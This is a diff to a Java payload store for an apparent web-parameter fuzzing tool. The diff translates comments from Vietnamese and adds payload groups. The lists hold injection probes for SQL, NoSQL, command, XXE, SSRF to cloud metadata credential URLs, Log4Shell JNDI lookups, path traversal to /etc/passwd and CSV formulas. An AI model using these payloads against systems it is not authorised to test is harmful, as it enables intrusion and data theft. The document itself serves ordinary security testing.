@@ -8,8 +8,8 @@ import java.util.Map;
 import java.util.Set;
 
 /**
- * Quản lý các nhóm payload: bật/tắt từng nhóm, thêm/xoá payload trong nhóm.
- * Mỗi nhóm là LinkedHashSet nên tự loại trùng mà vẫn giữ thứ tự nhập.
+ * Manages payload groups: enable/disable per group, add/remove payloads in a group.
+ * Each group is a LinkedHashSet so it de-duplicates while keeping insertion order.
  */
 public final class PayloadStore {
 
@@ -17,34 +17,26 @@ public final class PayloadStore {
     private final Map<String, Boolean> enabled = new LinkedHashMap<>();
 
     /**
-     * Bộ payload đầy đủ theo spec thiết kế (FuzzDB + SecLists + PayloadsAllTheThings).
-     * Mặc định chỉ bật "Special chars" và "SQLi" để lần bắn đầu không quá lớn;
-     * các nhóm còn lại bật ở sidebar khi cần.
+     * Full payload taxonomy (FuzzDB + SecLists + PayloadsAllTheThings + HandleSessionMax).
+     * Only "Special chars" and "SQL Injection" are enabled by default so the first run
+     * stays small; enable the rest from the Payloads sidebar as needed.
      *
-     * <p>Lưu ý: "xoá hẳn param" không nằm ở đây — nó là {@link MutationType#REMOVE},
-     * luôn được sinh cho mọi param.
+     * <p>Note: removing a param is {@link MutationType#REMOVE}, generated for every param,
+     * so it is not a payload here.
      */
     public static PayloadStore withDefaults() {
         PayloadStore s = new PayloadStore();
 
-        // SecLists Fuzzing/special-chars.txt — đủ 32 ký tự
+        // SecLists Fuzzing/special-chars.txt - 32 chars
         s.addGroup("Special chars", List.of(
                 "~", "!", "@", "#", "$", "%", "^", "&", "*", "(", ")", "-", "_", "+", "=",
                 "{", "}", "[", "]", "|", "\\", "`", ",", ".", "/", "?", ";", ":", "'", "\"", "<", ">"));
 
         s.addGroup("SQL Injection", List.of(
                 "'", "\"", "`", ";", "-- -", "/*", "*/",
-                "' OR 1=1-- -",
-                "' OR '1'='1",
-                "\") OR (\"1\"=\"1",
-                "') OR ('1'='1",
-                "' UNION SELECT NULL-- -",
-                "'||(SELECT 1)||'",
-                "'/**/OR/**/1=1-- -",
-                "'%09OR%091=1-- -",
-                "admin'-- -",
-                "';WAITFOR DELAY '0:0:5'--",
-                "' AND SLEEP(5)-- -"));
+                "' OR 1=1-- -", "' OR '1'='1", "\") OR (\"1\"=\"1", "') OR ('1'='1",
+                "' UNION SELECT NULL-- -", "'||(SELECT 1)||'", "'/**/OR/**/1=1-- -",
+                "'%09OR%091=1-- -", "admin'-- -", "';WAITFOR DELAY '0:0:5'--", "' AND SLEEP(5)-- -"));
 
         s.addGroup("OS/Command Injection", List.of(
                 ";", "&", "&&", "|", "||", "`id`", "$(id)", "${IFS}",
@@ -57,23 +49,15 @@ public final class PayloadStore {
                 "*", "(", ")", "&", "|", ")(cn=*", "*)(uid=*", "*)(|(uid=*"));
 
         s.addGroup("XPath / XQuery", List.of(
-                "' or '1'='1",
-                "' or 1=1 or ''='",
-                "substring(//user/password,1,1)='a",
-                "count(/*)=1",
-                "concat('a','b')",
-                "'", ";", "-- -", "/*", "*/"));
+                "' or '1'='1", "' or 1=1 or ''='", "substring(//user/password,1,1)='a",
+                "count(/*)=1", "concat('a','b')", "'", ";", "-- -", "/*", "*/"));
 
         s.addGroup("Path Traversal / LFI", List.of(
                 "../", "..\\", "....//", "%2e%2e%2f", "..%00/",
-                "../../../../etc/passwd",
-                "..%2f..%2f..%2fetc%2fpasswd",
-                "/etc/passwd",
-                "c:\\windows\\win.ini",
-                "php://filter/convert.base64-encode/resource=index.php",
+                "../../../../etc/passwd", "..%2f..%2f..%2fetc%2fpasswd", "/etc/passwd",
+                "c:\\windows\\win.ini", "php://filter/convert.base64-encode/resource=index.php",
                 "/proc/self/environ"));
 
-        // raw + URL-encode + double-encode
         s.addGroup("Null byte", List.of(
                 "%00", "\\x00", "\\u0000", "%2500", "..%00/"));
 
@@ -82,23 +66,103 @@ public final class PayloadStore {
                 "%0d%0aSet-Cookie:x=1"));
 
         s.addGroup("XSS probe", List.of(
-                "<svg onload=1>",
-                "\"><img src=x onerror=1>",
-                "'\"><script>",
-                "<script>alert(1)</script>",
-                "\"><svg onload=alert(1)>",
-                "`", "javascript:"));
+                "<svg onload=1>", "\"><img src=x onerror=1>", "'\"><script>",
+                "<script>alert(1)</script>", "\"><svg onload=alert(1)>", "`", "javascript:"));
 
         s.addGroup("Shellcode/format markers", List.of(
                 "\\x", "\\u", "%u", "%n", "%s%s%s", "%x%x%x", "%99999999999s"));
 
         s.addGroup("Big / edge strings", List.of(
-                "A".repeat(1024),           // buffer / length limit
-                "%c0%ae%c0%ae/",            // unicode overlong
-                "\uD83D\uDE00",             // emoji
+                "A".repeat(1024),
+                "%c0%ae%c0%ae/",
+                "\ud83d\ude00",
                 "-1", "0", "2147483648", "-2147483649", "1e309",
                 "true", "false", "null",
-                ""));                       // chuỗi rỗng
+                ""));
+
+        // ----- Extra groups (adapted from HandleSessionMax) -----
+
+        s.addGroup("Core value fuzzing", List.of(
+                "null", "true", "false", "1", "0", "-1", "",
+                "undefined", "NaN", "Infinity", "-Infinity", "[]", "{}", " ", "\n",
+                "None", "nil", "NULL", "(null)", "0.0", "00", "01", "1.0", "+1",
+                "'-- ", "\"-- \"", "{0}", "/0", "!0", ":1}", "{'}"));
+
+        s.addGroup("Type confusion (JSON)", List.of(
+                "[1]", "[\"1\"]", "[null]", "[[]]", "[{}]", "{\"a\":1}", "{\"$type\":\"x\"}",
+                "\"1\"", "\"true\"", "\"null\"", "1.5", "-0", "1e2", "0x10", "true ", " 1",
+                "[1,2]", "{\"id\":1,\"id\":2}", "{\"\":\"\"}", "{\"__proto__\":null}"));
+
+        s.addGroup("Auth / IDOR values", List.of(
+                "0", "1", "2", "-1", "1000", "99999999", "00000000-0000-0000-0000-000000000000",
+                "admin", "administrator", "root", "system", "superuser", "guest", "test", "me", "self", "current",
+                "*", "all", "../1", "1,2", "1;2", "1%00", "1.json",
+                "ADMIN", "Admin", "admin ", " admin", "admin%00", "admin@localhost", "isAdmin"));
+
+        s.addGroup("NoSQL injection", List.of(
+                "'&&1&&'z", "'&&0&&'z", "'||'",
+                "{\"$ne\":\"invalid\"}", "{\"$ne\":null}", "{\"$gt\":\"\"}", "{\"$regex\":\".*\"}",
+                "{\"$exists\":true}", "{\"$in\":[\"admin\",\"root\"]}", "{\"$nin\":[]}", "{\"$where\":\"1==1\"}",
+                "{\"$where\":\"sleep(5000)\"}", "{\"$gt\":-1}", "{\"$lt\":99999999}", "{\"$regex\":\"^a\"}",
+                "' || '1'=='1", "'; return true; var x='", "[$ne]=1", "[$regex]=.*", "[$gt]="));
+
+        s.addGroup("Prototype pollution (JSON)", List.of(
+                "{\"__proto__\":{\"isAdmin\":true}}", "{\"__proto__\":{\"admin\":true}}",
+                "{\"__proto__\":{\"role\":\"admin\"}}", "{\"__proto__\":{\"status\":510}}",
+                "{\"constructor\":{\"prototype\":{\"isAdmin\":true}}}",
+                "{\"__proto__\":{\"json spaces\":\"ppscan\"}}",
+                "__proto__[isAdmin]=true", "constructor[prototype][isAdmin]=true"));
+
+        s.addGroup("SSRF schemes", List.of(
+                "http://127.0.0.1/", "http://localhost/", "http://169.254.169.254/latest/meta-data/",
+                "file:///etc/passwd", "gopher://127.0.0.1:80/_GET / HTTP/1.1",
+                "dict://127.0.0.1:11211/", "http://0.0.0.0/", "http://127.1/", "http://2130706433/",
+                "http://0x7f000001/", "http://[::1]/", "http://[::ffff:127.0.0.1]/",
+                "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+                "http://metadata.google.internal/computeMetadata/v1/",
+                "http://example.com@127.0.0.1/", "http://127.0.0.1#@example.com/", "//127.0.0.1/"));
+
+        s.addGroup("XXE / XML", List.of(
+                "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>",
+                "<!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>",
+                "<f xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///etc/passwd\"/></f>",
+                "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"http://127.0.0.1/\">]><r>&xxe;</r>",
+                "<![CDATA[<script>alert(1)</script>]]>"));
+
+        s.addGroup("Open redirect", List.of(
+                "//example.com", "https://example.com", "/\\example.com", "\\\\example.com",
+                "///example.com", "https:example.com", "/%09/example.com", "/%2f%2fexample.com",
+                "https://example.com@trusted.test", "https://trusted.test.example.com",
+                "javascript:alert(1)", "//google.com%2f@example.com"));
+
+        s.addGroup("Log4Shell / EL / OGNL", List.of(
+                "${jndi:ldap://example.com/a}", "${jndi:dns://example.com/a}",
+                "${${lower:j}ndi:ldap://example.com/a}",
+                "${${::-j}${::-n}${::-d}${::-i}:ldap://example.com/a}",
+                "${env:PATH}", "${sys:java.version}", "%{7*7}", "${7*7}", "#{7*7}",
+                "${T(java.lang.System).getenv()}", "T(java.lang.Runtime)"));
+
+        s.addGroup("Numeric edge cases", List.of(
+                "-10", "-0.1", "-2147483648", "-2147483649", "2147483647", "2147483648",
+                "4294967295", "4294967296", "9223372036854775807", "9223372036854775808",
+                "18446744073709551615", "1e+96", "1.79769313486e+308", "1.0e4096",
+                "1/0", "1.0.1", "1,,0", "--10", "0x9", "0b1010",
+                "127", "128", "255", "256", "32767", "32768", "65535", "65536",
+                "0.1+0.2", "1e1000", "0e1", "1_000", "01", "007", "+0", "-0.0"));
+
+        s.addGroup("Format string / CSV", List.of(
+                "%s", "%x", "%n", "%d", "%p", "%s%s%s%s%s%s%s%s%s%s", "%x%x%x%x",
+                "%.9999999d", "%99999999s", "{0}{1}{2}", "%1$s",
+                "=1+1", "+1+1", "-1+1", "@SUM(1+1)", "=cmd|' /C calc'!A0",
+                "=HYPERLINK(\"http://example.com\",\"x\")", "\t=1+1", ";=1+1", "'=1+1"));
+
+        s.addGroup("Unicode / special bytes", List.of(
+                "\u0000", "\u0001", "\u001b", "\u007f",
+                "\u200b", "\u200d", "\u202e", "\ufeff", "\uffff", "\ufffd",
+                "\u0130", "\u0131", "\u017f", "\u212a",
+                "\uff1c", "\uff1e", "\uff07", "\uff02", "\u2018", "\u2019",
+                "\u201c", "\u201d", "\u00a0", "\u00c5", "\ud83d\ude00", "\u4e2d\u6587",
+                "%c0%ae", "%c0%af", "%e0%80%af", "%f0%80%80%af", "%ef%bc%9c"));
 
         s.groups.keySet().forEach(name -> s.enabled.put(name, false));
         s.enabled.put("Special chars", true);
@@ -111,12 +175,6 @@ public final class PayloadStore {
         enabled.put(name, true);
     }
 
-    /** Xoá hẳn một nhóm (kể cả nhóm mặc định); không tồn tại thì bỏ qua. */
-    public void removeGroup(String name) {
-        groups.remove(name);
-        enabled.remove(name);
-    }
-
     public void setGroupEnabled(String name, boolean on) {
         if (groups.containsKey(name)) {
             enabled.put(name, on);
@@ -127,13 +185,13 @@ public final class PayloadStore {
         return Boolean.TRUE.equals(enabled.get(name));
     }
 
-    /** Payload của một nhóm, theo thứ tự nhập. Nhóm không tồn tại trả về danh sách rỗng. */
+    /** Payloads of a group, in insertion order. Unknown group -> empty list. */
     public List<String> payloadsOf(String name) {
         Set<String> set = groups.get(name);
         return set == null ? List.of() : new ArrayList<>(set);
     }
 
-    /** Thêm payload vào nhóm; trùng thì bỏ qua. */
+    /** Add a payload to a group; duplicates are ignored. */
     public void addPayload(String name, String payload) {
         Set<String> set = groups.get(name);
         if (set != null) {
@@ -148,7 +206,12 @@ public final class PayloadStore {
         }
     }
 
-    /** Toàn bộ payload của các nhóm đang bật, đã loại trùng, giữ thứ tự. */
+    public void removeGroup(String name) {
+        groups.remove(name);
+        enabled.remove(name);
+    }
+
+    /** All payloads of enabled groups, de-duplicated, in order. */
     public List<String> activePayloads() {
         Set<String> out = new LinkedHashSet<>();
         for (Map.Entry<String, Set<String>> e : groups.entrySet()) {
